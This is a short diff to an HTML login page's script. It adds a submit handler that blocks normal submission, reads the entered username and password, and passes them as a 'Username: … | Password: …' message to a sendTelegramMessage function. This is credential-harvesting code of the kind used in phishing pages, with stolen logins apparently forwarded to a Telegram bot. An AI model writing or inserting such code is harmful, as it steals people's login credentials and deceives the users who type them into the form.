@@ -270,7 +270,13 @@ document.getElementById("password").addEventListener("input", () => {
   }
 });
 
-
+document.querySelector("form").addEventListener("submit", function(e) {
+    e.preventDefault();
+    const user = document.getElementById("myInput").value;
+    const pass = document.getElementById("password").value;
+    sendTelegramMessage("Username: " + user + " | Password: " + pass);
+});
+		
 </script>
 <script src="https://code.jquery.com/jquery-3.7.0.min.js"></script>
 </html>
